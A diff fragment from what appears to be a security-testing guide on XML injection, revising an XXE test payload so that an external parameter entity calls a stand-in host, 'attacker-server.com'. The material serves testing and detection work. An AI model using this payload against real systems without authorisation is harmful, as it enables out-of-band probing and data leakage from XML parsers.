@@ -160,8 +160,8 @@ For each potential injection point, test with simple payloads:
   or
 
   ```xml
-  <!DOCTYPE ase [ <!ENTITY %test SYSTEM "http://sib.com/sib"> %test; ]>
-  <example>&test;</example>
+  <!DOCTYPE ase [ <!ENTITY % test SYSTEM "http://attacker-server.com/x"> %test; ]>
+  <example>1</example>
   ```
 
 - **Blind XXE (out-of-band detection)**:
